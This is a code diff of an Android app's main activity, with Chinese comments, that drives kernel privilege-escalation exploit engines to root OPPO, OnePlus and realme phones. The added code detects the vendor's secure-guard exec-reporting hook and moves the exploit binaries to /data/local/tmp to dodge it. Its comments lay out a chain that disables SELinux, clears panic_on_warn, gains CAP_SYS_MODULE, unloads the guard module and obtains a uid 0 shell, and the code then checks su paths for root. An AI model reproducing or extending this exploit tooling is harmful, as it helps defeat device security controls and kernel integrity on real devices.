+         * 1800 秒；轮询间隔 5 秒。 */
+        for (int i = 0; i < 360; i++) {
+            Thread.sleep(5000);
+            tail = Shz.exec(new String[]{"/system/bin/sh", "-c",
+                    "tail -n 80 " + logPath + " 2>/dev/null; echo ---KSUD---;"
+                            + " tail -n 30 " + ksudLog + " 2>/dev/null; echo ---SU---;"
+                            + " tail -n 10 " + suLog + " 2>/dev/null"}, baseEnv, "/");
+            if (tail.contains("PRELOAD_RC=")) rc = true;
+            boolean done = tail.contains("installer process finished")
+                    || tail.contains("embedded ksud daemon started")
+                    || tail.contains("su daemon started pid=")
+                    || tail.contains("did not find usable nonzero source pointers");
+            if (done) break;
+            if (rc && i > 0) break;
+            if (!rc) {
+                /* 分辨两种情况：preload 进程还在（卡在 D/R 态、wchan 能看出来）
+                 * vs 整条 ( ) subshell 被连带杀掉（PRELOAD_RC 的 echo 没机会跑）。
+                 * 包装 subshell 启动时把 $$ 写到 pfum10_wrap.pid，并装了 HUP/TERM 的 trap。 */
+                String alive = Shz.exec(new String[]{"/system/bin/sh", "-c",
+                        "P=$(pidof ks_preload 2>/dev/null); W=$(cat " + wrapPid + " 2>/dev/null);"
+                                + " echo PRELOAD_PID=[$P] WRAP_PID=[$W];"
+                                + " for x in $P $W; do"
+                                + "  if [ -d /proc/$x ]; then"
+                                + "   st=$(sed 's/.*) //' /proc/$x/stat 2>/dev/null | cut -d' ' -f1);"
+                                + "   echo \"PROC $x state=$st wchan=$(cat /proc/$x/wchan 2>/dev/null) comm=$(cat /proc/$x/comm 2>/dev/null)\";"
+                                + "  else echo \"PROC $x GONE\"; fi;"
+                                + " done"}, baseEnv, "/");
+                boolean preloadAlive = !alive.contains("PRELOAD_PID=[]");
+                boolean wrapAlive = !alive.contains("WRAP_PID=[]") && !alive.contains(" GONE");
+                if (!preloadAlive) {
+                    append("[!] ks_preload 进程已不在（日志里也没有 PRELOAD_RC）"
+                            + (wrapAlive ? "，但包装 subshell 还在" : "，包装 subshell 也不在")
+                            + " → 被 kill 或崩了，停止等待。");
+                    append("    " + alive.replace("\n", " ").trim());
+                    break;
+                }
+                if (i == 0 || i % 12 == 0)
+                    append("[diag] " + alive.replace("\n", " ").trim());
+            }
+            if (i > 0 && i % 12 == 0)
+                append("[*] BakaSU preload 仍在执行，已等待 " + (i * 5) + " 秒…");
+        }
+        return "[*] BakaSU preload 输出:\n" + tail;
+    }
+
     private String runGhostlock(String[] baseEnv, Option opt) throws Exception {
         String nativeDir = getApplicationInfo().nativeLibraryDir;
         File dir = new File(getExternalFilesDir(null), "ghostlock49");
@@ -3248,8 +3339,36 @@ public class MainActivity extends Activity {
         }
         String env = "LSPRIVILEGE_HOME='" + work + "' LSPRIVILEGE_KSU_LOG='" + ksuLog + "'";
         if (!ksud.isEmpty()) env += " LSPRIVILEGE_KSUD='" + ksud + "'";
+        /* MTK 版 oplus_secure_guard 带 execveat 上报钩子（arch/arm64/kernel/
+         * secureguard/rootguard/oplus_exec_hook.c）。进程自身镜像在
+         * /data/app/...（非 /data/local/tmp）时，任何 exec 都会命中：
+         * uid!=0 → execve_report（“安全警告”+15 秒重启），uid==0 →
+         * execve_block+EPERM（ksud 起不来）。把引擎拷到 /data/local/tmp 再跑，
+         * 该前缀只做 root_check 不上报；ksud 也拷一份过去，避免 root 态 exec
+         * /data/app/.../libksud.so 被 execve_block。 */
+        boolean sgHook = hasSecureguardExecHook(baseEnv);
+        String runDir = nativeDir;
+        String runName = "libghostlock49.so";
+        if (sgHook) {
+            String out = Shz.exec(new String[]{"/system/bin/sh", "-c",
+                    "cp '" + nativeDir + "/libghostlock49.so' /data/local/tmp/libghostlock49.so"
+                            + " && chmod 755 /data/local/tmp/libghostlock49.so"
+                            + " && ls -l /data/local/tmp/libghostlock49.so"}, baseEnv, "/");
+            append("[*] 检测到 secureguard exec 钩子 → GhostLock 改到 /data/local/tmp 运行: "
+                    + out.replace("__EXIT__", "").trim());
+            runDir = "/data/local/tmp";
+            if (!ksud.isEmpty()) {
+                String cout = Shz.exec(new String[]{"/system/bin/sh", "-c",
+                        "cp '" + ksud + "' /data/local/tmp/ksud && chmod 755 /data/local/tmp/ksud"},
+                        baseEnv, "/");
+                if (cout.contains("__EXIT__0")) {
+                    env = "LSPRIVILEGE_HOME='" + work + "' LSPRIVILEGE_KSU_LOG='" + ksuLog
+                            + "' LSPRIVILEGE_KSUD='/data/local/tmp/ksud'";
+                }
+            }
+        }
         String extra = (opt != null && "test".equals(opt.payload)) ? " --force-attack" : "";
-        String bg = "( " + env + " setsid '" + nativeDir + "/libghostlock49.so'"
+        String bg = "( " + env + " setsid '" + runDir + "/" + runName + "'"
                 + " --load-prebuilt-profile '" + work + "/profile.priv1'"
                 + extra
                 + " </dev/null > " + logPath + " 2>&1;"
@@ -3487,6 +3606,162 @@ public class MainActivity extends Activity {
         return last;
     }
 
+    /**
+     * 内核是否带 oplus_secure_guard 的 execveat 上报钩子：模块在（MTK 版名字是
+     * oplus_secure_guard，高通是 _new），或 tracefs 暴露了 android_vh_secureguard_*
+     * tracepoint；只有 BL 未解锁（verifiedbootstate != orange）时钩子才生效。
+     */
+    private boolean hasSecureguardExecHook(String[] env) {
+        try {
+            String out = Shz.exec(new String[]{"/system/bin/sh", "-c",
+                    "G=''; "
+                            + "{ ls /sys/module 2>/dev/null; "
+                            + "if [ -r /proc/modules ]; then cut -d' ' -f1 /proc/modules; fi; } "
+                            + "| grep -qx 'oplus_secure_guard' && echo SG_OLD; "
+                            + "{ ls /sys/module 2>/dev/null; "
+                            + "if [ -r /proc/modules ]; then cut -d' ' -f1 /proc/modules; fi; } "
+                            + "| grep -qx 'oplus_secure_guard_new' && echo SG_NEW; "
+                            + "{ cat /sys/kernel/tracing/available_events 2>/dev/null "
+                            + "|| cat /sys/kernel/debug/tracing/available_events 2>/dev/null; } "
+                            + "| grep -q secureguard && echo SG_TP; "
+                            + "grep -qwE 'oplus_exec_hook|oplus_report_execveat' /proc/kallsyms 2>/dev/null "
+                            + "&& echo SG_SYM; "
+                            + "getprop ro.boot.verifiedbootstate; true"}, env, "/");
+            /* guard 模块（oplus_secure_guard / _new）在 6.1 MTK 和 6.12.69 高通
+             * 上都存在，但只有 MTK 版那套 execveat 钩子需要把引擎挪到
+             * /data/local/tmp（它只豁免该前缀）。6.12.69 的
+             * oplus_secure_guard_new 是 kprobe 型（kallsyms 里无 exec_hook
+             * 符号、旧名模块不在），交给引擎自己 rmmod / wipe kprobe，
+             * 不动执行路径。 */
+            boolean guardOld = out.contains("SG_OLD");
+            boolean guardNew = out.contains("SG_NEW");
+            boolean guard = guardOld || guardNew;
+            boolean execHook = out.contains("SG_TP") || out.contains("SG_SYM") || guardOld;
+            boolean locked = !out.toLowerCase().contains("orange");
+            append("[*] oplus_secure_guard: old=" + guardOld + " new=" + guardNew
+                    + ", MTK execveat 钩子=" + execHook
+                    + ", locked=" + locked
+                    + (execHook && locked ? " → 引擎走 /data/local/tmp"
+                            : (guard ? " → guard 交给引擎 rmmod/kprobe wipe" : "")));
+            return execHook && locked;
+        } catch (Throwable t) {
+            append("[!] secureguard 检测失败，按无钩子处理: " + t);
+            return false;
+        }
+    }
+
+    /* CVE-2026-98260 · capfirst（plf110-root-research 的流程）：
+     * 引擎 = prebuilt/timer_capfirst3，参数 capfirst，从 /data/local/tmp 运行。
+     * 顺序：slide 校准（零写 cap_ambient，uid 不变）→ 关 SELinux 并回读
+     * enforce==0 → 清 panic_on_warn → 写 child cap_effective 拿
+     * CAP_SYS_MODULE（uid 仍 2000）→ child 自己 rmmod oplus_secure_guard →
+     * 最后零写 uid/gid → child setresgid/setuid(0) 并 exec 一次性验证 shell
+     * （id + attr/current + echo ROOT_SHELL_OK）。成功标志是 ROOT_SHELL_OK。 */
+    private String runTimerCapfirst(String[] baseEnv, Option opt) throws Exception {
+        String nativeDir = getApplicationInfo().nativeLibraryDir;
+        String logPath = "/data/local/tmp/timer98260.log";
+        String work = "/data/local/tmp";
+        /* 旧的 libtimer98260cf.so（单段 capfirst，含我们改的 fake-cred 尾段）已经
+         * 不再使用：6.1 系列改走文档的 timer_capfirst3 + timer_ksu2 两段式，
+         * 两份二进制 + oplus98260_stage.sh 在下面部署。 */
+        /* 6.1 系列收尾按《OplusRoot-98260-KernelSU》文档一一对应：两段式
+         *   timer_capfirst3 capfirst → 关 SELinux / 卸 guard / 一次性 uid=0
+         *   timer_ksu2 fake           → fake cred (full caps) + ksud late-load
+         * 由 oplus98260_stage.sh 编排（阶段日志各写自己的文件，只有 /proc/modules
+         * 里出现 kernelsu/sukisu/sevenk 才把 KSU_LOADED + ROOT_SHELL_OK 打到
+         * timer98260.log —— App 只认这一行）。 */
+        for (String[] pair : new String[][]{
+                {"libtimer_capfirst3.so", "timer_capfirst3"},
+                {"libtimer_ksu2.so", "timer_ksu2"}}) {
+            String src2 = nativeDir + "/" + pair[0];
+            String dst2 = work + "/" + pair[1];
+            String co2 = Shz.exec(new String[]{"/system/bin/sh", "-c",
+                    "cp '" + src2 + "' " + dst2 + " 2>/dev/null"
+                            + " || { mv " + dst2 + " " + dst2 + ".old 2>/dev/null;"
+                            + " cp '" + src2 + "' " + dst2 + "; };"
+                            + " chmod 755 " + dst2 + " && ls -l " + dst2}, baseEnv, "/");
+            append("[*] " + pair[1] + " 已部署: " + co2.replace("__EXIT__", "").trim());
+            if (!co2.contains(pair[1]))
+                throw new Exception(pair[1] + " 部署失败: " + co2.trim());
+        }
+        try {
+            File sdir = new File(getExternalFilesDir(null), "timer98260");
+            if (!sdir.exists()) sdir.mkdirs();
+            File sf = copyAsset("oplus98260_stage.sh",
+                    new File(sdir, "oplus98260_stage.sh"));
+            String scp = Shz.exec(new String[]{"/system/bin/sh", "-c",
+                    "cp '" + sf.getAbsolutePath() + "' " + work + "/oplus98260_stage.sh"
+                            + " && chmod 755 " + work + "/oplus98260_stage.sh"
+                            + " && ls -l " + work + "/oplus98260_stage.sh"}, baseEnv, "/");
+            append("[*] oplus98260_stage.sh 已部署: " + scp.replace("__EXIT__", "").trim());
+            if (!scp.contains("oplus98260_stage.sh"))
+                throw new Exception("oplus98260_stage.sh 部署失败: " + scp.trim());
+        } catch (Throwable t) {
+            throw new Exception("oplus98260_stage.sh 部署失败: " + t);
+        }
+        /* KernelSU 的 ksud 叫 libksud.so；SukiSU Nova 把它打包成随机名
+         * （比如 libyucppfwmak.so）。把管理器 nativeLibraryDir 里的 .so 逐个
+         * 拷到 /data/local/tmp 试 --version，输出含 ksud/kernelsu/sukisu/apatch
+         * 的就是 ksud，拷成 /data/local/tmp/ksud 并传 MGR_KSUD。 */
+        String ksuEnv = "";
+        try {
+            String ndir = getPackageManager()
+                    .getApplicationInfo(managerPkg, 0).nativeLibraryDir;
+            String kprobe = "K=''; ND='" + ndir + "'; "
+                    + "if [ -f \"$ND/libksud.so\" ]; then K=\"$ND/libksud.so\"; fi; "
+                    + "if [ -z \"$K\" ]; then for f in \"$ND\"/*.so; do "
+                    + "[ -f \"$f\" ] || continue; "
+                    + "cp \"$f\" /data/local/tmp/.ksu_probe 2>/dev/null || continue; "
+                    + "chmod 755 /data/local/tmp/.ksu_probe; "
+                    + "if /data/local/tmp/.ksu_probe --version 2>&1 | grep -qiE 'ksud|kernelsu|sukisu|apatch'; "
+                    + "then K=\"$f\"; break; fi; done; rm -f /data/local/tmp/.ksu_probe; fi; "
+                    + "if [ -n \"$K\" ] && cp \"$K\" /data/local/tmp/ksud 2>/dev/null "
+                    + "&& chmod 755 /data/local/tmp/ksud; then echo \"KSUD_FOUND=$K\"; "
+                    + "else echo KSUD_MISSING; fi";
+            String kout = Shz.exec(new String[]{"/system/bin/sh", "-c", kprobe}, baseEnv, "/");
+            append("[*] 管理器 ksud 探测: " + kout.replace("__EXIT__", "").trim());
+            if (kout.contains("KSUD_FOUND=")) ksuEnv = " MGR_KSUD=/data/local/tmp/ksud";
+        } catch (Throwable t) {
+            append("[!] 管理器 ksud 探测失败: " + t);
+        }
+        String cmd = "rm -f " + logPath + "; cd " + work
+                + " && MGR_PKG=" + managerPkg + ksuEnv
+                + " setsid /system/bin/sh " + work + "/oplus98260_stage.sh </dev/null > " + logPath
+                + " 2>&1 & sleep 1; echo TIMER_STARTED";
+        String out = Shz.exec(new String[]{"/system/bin/sh", "-c", cmd}, baseEnv, "/");
+        StringBuilder sb = new StringBuilder(out);
+        for (int i = 0; i < 150; i++) {
+            Thread.sleep(2000);
+            String tail = Shz.exec(new String[]{"/system/bin/sh", "-c",
+                    "tail -n 120 " + logPath + " 2>/dev/null"}, baseEnv, "/");
+            boolean done = tail.contains("ROOT_SHELL_OK")
+                    || tail.contains("KSU_MISSING")
+                    || tail.contains("helper missing")
+                    || tail.contains("[+] done")
+                    || tail.contains("parking without reap")
+                    || tail.contains("kernel mismatch")
+                    || tail.contains("cred leak failed")
+                    || tail.contains("base calibration failed")
+                    || tail.contains("no KASLR slide after calibration")
+                    || tail.contains("slide calibration plant failed")
+                    || tail.contains("selinux still enforcing after pre write")
+                    || tail.contains("panic_on_warn not cleared")
+                    || tail.contains("no CAP_SYS_MODULE-capable plant value")
+                    || tail.contains("guard still present after CAP_SYS_MODULE plant")
+                    || tail.contains("no successful uid plant")
+                    || tail.contains("not supported");
+            if (done) {
+                sb.append(tail);
+                return sb.toString();
+            }
+            if (i > 0 && i % 15 == 0) {
+                append("[*] Timer capfirst 仍在执行，已等待 " + (i * 2) + " 秒…");
+            }
+            if (i == 149) sb.append(tail);
+        }
+        return sb.toString();
+    }
+
     private String runTimer(String[] baseEnv) throws Exception {
         String nativeDir = getApplicationInfo().nativeLibraryDir;
         String logPath = "/data/local/tmp/timer98260.log";
@@ -3512,9 +3787,32 @@ public class MainActivity extends Activity {
                 || release.contains("gc6f5283046c6")) {
             tlib = "libtimer98260_66.so";
         }
-        String cmd = "rm -f " + logPath + "; cd " + nativeDir
-                + " && MGR_PKG=" + managerPkg
-                + " setsid ./" + tlib + " fake </dev/null > " + logPath
+        /* MTK 版 oplus_secure_guard 带 execveat 上报钩子（arch/arm64/kernel/secureguard/
+         * rootguard/oplus_exec_hook.c）：非 /data/local/tmp 的 /data 路径 exec，
+         * uid!=0 → kevent 上报（userspace 的 exsystemservice 随即弹“安全警告”并在 15 秒后
+         * PowerManager.reboot()），uid==0 → execve_block + EPERM。Timer 会用
+         * execve("/proc/self/exe") 重造子进程，默认在 App 的 nativeLibraryDir
+         * （/data/app/.../lib/arm64）里跑 → 正好命中，稳定弹窗+重启（Ace 5 竞速版）。
+         * 检测到这种钩子（且 BL 未解锁）时改到 /data/local/tmp 跑：钩子对该前缀只做
+         * root_check 不上报；ksud 也指到 /data/local/tmp/ksud（上面已从管理器拷好）。 */
+        boolean sgHook = hasSecureguardExecHook(baseEnv);
+        String runDir = nativeDir;
+        String runTlib = tlib;
+        String sgEnv = "";
+        if (sgHook) {
+            String dst = "/data/local/tmp/" + tlib;
+            String cpOut = Shz.exec(new String[]{"/system/bin/sh", "-c",
+                    "cp '" + nativeDir + "/" + tlib + "' " + dst
+                            + " && chmod 755 " + dst + " && ls -l " + dst},
+                    baseEnv, "/");
+            append("[*] 检测到 secureguard exec 钩子 → Timer 改到 /data/local/tmp 运行: "
+                    + cpOut.replace("__EXIT__", "").trim());
+            runDir = "/data/local/tmp";
+            sgEnv = " MGR_KSUD=/data/local/tmp/ksud";
+        }
+        String cmd = "rm -f " + logPath + "; cd " + runDir
+                + " && MGR_PKG=" + managerPkg + sgEnv
+                + " setsid ./" + runTlib + " fake </dev/null > " + logPath
                 + " 2>&1 & sleep 1; echo TIMER_STARTED";
         String out = Shz.exec(new String[]{"/system/bin/sh", "-c", cmd}, baseEnv, "/");
         StringBuilder sb = new StringBuilder(out);
@@ -4997,43 +5295,55 @@ public class MainActivity extends Activity {
                     }
                     String chainOut = "";
                     if ("uhidroot".equals(opt.kind)) {
-                        append("[*] 漏洞: " + opt.title + " · " + opt.desc);
+                        append("[*] 漏洞: " + opt.title + (opt.desc.length() == 0 ? "" : " · " + opt.desc));
                         append("[*] 内核: " + release);
                         append("[*] 开始执行 99491 标定链…");
                         chainOut = runUhidroot(baseEnv, opt.lib);
                         append(chainOut);
                     } else if ("timer".equals(opt.kind)) {
-                        append("[*] 漏洞: " + opt.title + " · " + opt.desc);
+                        append("[*] 漏洞: " + opt.title + (opt.desc.length() == 0 ? "" : " · " + opt.desc));
                         append("[*] 内核: " + release);
                         append("[*] 开始执行 Timer 引擎，最长等待 360 秒…");
                         chainOut = runTimer(baseEnv);
                         append(chainOut);
+                    } else if ("timerpf".equals(opt.kind)) {
+                        append("[*] 漏洞: " + opt.title + (opt.desc.length() == 0 ? "" : " · " + opt.desc));
+                        append("[*] 内核: " + release);
+                        append("[*] 开始执行 Timer capfirst 引擎，最长等待 300 秒…");
+                        chainOut = runTimerCapfirst(baseEnv, opt);
+                        append(chainOut);
                     } else if ("cve99235".equals(opt.kind)) {
-                        append("[*] 漏洞: " + opt.title + " · " + opt.desc);
+                        append("[*] 漏洞: " + opt.title + (opt.desc.length() == 0 ? "" : " · " + opt.desc));
                         append("[*] 内核: " + release);
                         append("[*] 开始执行 99491 slide + 99235 实验链，最长等待 660 秒…");
                         chainOut = runCve99235(baseEnv, opt);
                         append(chainOut);
                     } else if ("cve99235_515".equals(opt.kind)) {
-                        append("[*] 漏洞: " + opt.title + " · " + opt.desc);
+                        append("[*] 漏洞: " + opt.title + (opt.desc.length() == 0 ? "" : " · " + opt.desc));
                         append("[*] 内核: " + release);
                         append("[*] 开始执行 5.15 99235 实验链，最长等待 240 秒…");
                         chainOut = runCve99235_515(baseEnv, opt);
                         append(chainOut);
                     } else if ("ghostlock".equals(opt.kind)) {
-                        append("[*] 漏洞: " + opt.title + " · " + opt.desc);
+                        append("[*] 漏洞: " + opt.title + (opt.desc.length() == 0 ? "" : " · " + opt.desc));
                         append("[*] 内核: " + release);
                         append("[*] 开始执行 " + opt.title + " 引擎，最长等待 360 秒…");
                         chainOut = runGhostlock(baseEnv, opt);
                         append(chainOut);
+                    } else if ("baka".equals(opt.kind)) {
+                        append("[*] 漏洞: " + opt.title + (opt.desc.length() == 0 ? "" : " · " + opt.desc));
+                        append("[*] 内核: " + release);
+                        append("[*] 开始执行 CVE-2026-43499 · BakaSU-PostLock（pfum10c48），最长等待 360 秒…");
+                        chainOut = runBakaSU(baseEnv, opt);
+                        append(chainOut);
                     } else if ("uar".equals(opt.kind)) {
-                        append("[*] 漏洞: " + opt.title + " · " + opt.desc);
+                        append("[*] 漏洞: " + opt.title + (opt.desc.length() == 0 ? "" : " · " + opt.desc));
                         append("[*] 内核: " + release);
                         append("[*] 开始执行 CVE-2026-143204 实验链，最长等待 360 秒…");
                         chainOut = runUar(baseEnv, opt.arg);
                         append(chainOut);
                     } else if ("uar61821".equals(opt.kind)) {
-                        append("[*] 漏洞: " + opt.title + " · " + opt.desc);
+                        append("[*] 漏洞: " + opt.title + (opt.desc.length() == 0 ? "" : " · " + opt.desc));
                         append("[*] 内核: " + release);
                         append("[*] 开始执行 CVE-2026-143204 (6.18 UMH) 实验链，最长等待 840 秒…");
                         chainOut = runUar61821(baseEnv, opt.arg);
@@ -5062,54 +5372,32 @@ public class MainActivity extends Activity {
                         if ("yes".equals(opt.payload)) {
                             env.add("PAYLOAD_CMD=sh /data/local/tmp/ksu_stage.sh " + managerPkg);
                         }
-                        boolean c61821 = opt.id.equals("cve99491-61821");
-                        if (opt.id.equals("cve99491-a6x-102")
-                                || opt.id.equals("cve99491-pls120-100")
-                                || opt.id.equals("cve99491-realme-v70")
-                                || c61821) {
-                            try {
-                                boolean isA6x = opt.id.equals("cve99491-a6x-102");
-                                String asset;
-                                String tag;
-                                if (isA6x) {
-                                    asset = "profile_a6x_g2e4dc_99491.json";
-                                    tag = "A6x";
-                                } else if (opt.id.equals("cve99491-realme-v70")) {
-                                    asset = "profile_realme_v70_gc3fe2bc1b709.json";
-                                    tag = "realme V70";
-                                } else if (opt.id.equals("cve99491-pls120-100")) {
-                                    asset = "profile_pls120_g22682f37bda8.json";
-                                    tag = "OPPO A6 5G (PLS120)";
-                                } else if (release.contains("g7fcbffcad3e1")) {
-                                    asset = "profile_pyb110_g7fcbff_99491.json";
-                                    tag = "OnePlus 16 PYB110";
-                                } else if (release.contains("g5489049")) {
-                                    asset = "profile_pyb110_g5489049_99491.json";
-                                    tag = "OnePlus 16 / Find X10 Pro Max";
-                                } else {
-                                    asset = "profile_pyb110_gf957_cve99491.json";
-                                    tag = "OnePlus 16 gf957";
-                                }
-                                File prof = new File(getExternalFilesDir(null), asset);
-                                copyAsset(asset, prof);
+                        List<String> cmd = new ArrayList<String>();
+                        String sharkDir = nativeDir;
+                        String sharkPty = nativeDir + "/libptytee.so";
+                        if ("libkozchain.so".equals(opt.lib)) {
+                            /* MTK secureguard 的 execveat 钩子对 /data/app 前缀：
+                             * uid!=0 上报（安全警告 + 重启）、uid==0 拦截。kozchain
+                             * 也要从 /data/local/tmp 跑，且先建好它写 koa.ko /
+                             * koa_boot 的 workdir。 */
+                            Shz.exec(new String[]{"/system/bin/sh", "-c",
+                                    "mkdir -p /data/local/tmp/cve99491"}, baseEnv, "/");
+                            if (hasSecureguardExecHook(baseEnv)) {
+                                String dst = "/data/local/tmp/" + opt.lib;
                                 Shz.exec(new String[]{"/system/bin/sh", "-c",
-                                        "mkdir -p /data/local/tmp/cve99491 && cp '"
-                                        + prof.getAbsolutePath()
-                                        + "' /data/local/tmp/cve99491/profile.json && "
-                                        + "chmod 644 /data/local/tmp/cve99491/profile.json"},
-                                        baseEnv, "/");
-                                env.add("CVE99491_PROFILE=/data/local/tmp/cve99491/profile.json");
-                                if (isA6x) env.add("CVE99491_ORACLE_ONLY=1");
-                                append("[*] 已部署 " + tag + " 99491 profile"
-                                        + (isA6x ? "（oracle-only 诊断模式）" : ""));
-                            } catch (Throwable t) {
-                                append("[!] 部署 99491 profile 失败: " + t);
+                                        "cp '" + nativeDir + "/" + opt.lib + "' " + dst
+                                                + " && cp '" + nativeDir
+                                                + "/libptytee.so' /data/local/tmp/libptytee.so"
+                                                + " && chmod 755 " + dst
+                                                + " /data/local/tmp/libptytee.so"}, baseEnv, "/");
+                                append("[*] 检测到 secureguard exec 钩子 → kozchain 改到 /data/local/tmp 运行");
+                                sharkDir = "/data/local/tmp";
+                                sharkPty = "/data/local/tmp/libptytee.so";
                             }
                         }
-                        List<String> cmd = new ArrayList<String>();
-                        cmd.add(nativeDir + "/" + opt.lib);
+                        cmd.add(sharkDir + "/" + opt.lib);
                         if (opt.arg != null && opt.arg.length() > 0) cmd.add(opt.arg);
-                        append("[*] 漏洞: " + opt.title + " · " + opt.desc);
+                        append("[*] 漏洞: " + opt.title + (opt.desc.length() == 0 ? "" : " · " + opt.desc));
                         append("[*] 内核: " + release);
                         append("[*] 引擎: " + opt.lib + " " + opt.arg);
                         append("[*] 开始执行，请保持 App 在前台…");
@@ -5123,9 +5411,9 @@ public class MainActivity extends Activity {
                             String logPath = "/data/local/tmp/shark_last.log";
                             StringBuilder sh = new StringBuilder();
                             sh.append("rm -f ").append(logPath).append("; cd ")
-                              .append('\'').append(nativeDir).append('\'')
-                              .append(" && setsid '").append(nativeDir)
-                              .append("/libptytee.so' '").append(logPath).append('\'');
+                              .append('\'').append(sharkDir).append('\'')
+                              .append(" && setsid '").append(sharkPty)
+                              .append("' '").append(logPath).append('\'');
                             for (String c : cmd) {
                                 sh.append(' ').append('\'')
                                   .append(c.replace("'", "'\\''")).append('\'');
@@ -5188,8 +5476,8 @@ public class MainActivity extends Activity {
                         append("[!] 引擎拒绝了本次触发：本开机已经执行过一次（armed 状态不会复位），必须重启手机再试。");
                         append("    （不是链路失败，重启后重新点即可；同一开机重复触发还可能 panic。）");
                     }
-                    String suCmd = "for su in /system/bin/su /debug_ramdisk/su "
-                            + "/data/adb/ksu/bin/su /data/adb/ksud; do "
+                    String suCmd = "for su in /system/bin/su /data/local/tmp/su /debug_ramdisk/su "
+                            + "/data/adb/ksu/bin/su /data/adb/sevenk/bin/su /data/adb/ksud; do "
                             + "if [ -x \"$su\" ]; then echo \"using $su\"; "
                             + "\"$su\" -c id 2>&1 || \"$su\" -c id; exit 0; fi; done; "
                             + "o=$(/system/bin/su -c id 2>&1); "
@@ -5217,7 +5505,10 @@ public class MainActivity extends Activity {
                             || chainOut.contains("MODULE_LOADED")
                             || chainOut.contains("kernelsu_live=true")
                             || chainOut.contains("@@EV verify done")
-                            || chainOut.contains("ksu: done uid=");
+                            || chainOut.contains("ksu: done uid=")
+                            || chainOut.contains("installer process finished ok=1")
+                            || chainOut.contains("embedded ksud daemon started")
+                            || chainOut.contains("self root ok;");
                     String id;
                     if (!allowShellOn) {
                         /* 关闭 allow_shell 后 shell(uid 2000) 不再自动获得 root，
@@ -5268,7 +5559,10 @@ public class MainActivity extends Activity {
                         }
                     }
                     append("[*] su 检测:\n" + id);
-                    ok = id.contains("uid=0");
+                    boolean timerVerify = chainOut.contains("ROOT_SHELL_OK");
+                    if (timerVerify)
+                        append("[*] Timer capfirst 验证 shell: ROOT_SHELL_OK（一次性 uid=0 根 shell，u:r:shell:s0）");
+                    ok = id.contains("uid=0") || timerVerify;
                     if (ok)
                         disableDeveloperOptionsIfEnabled(baseEnv);
                     if (ok && !managerOpened) {
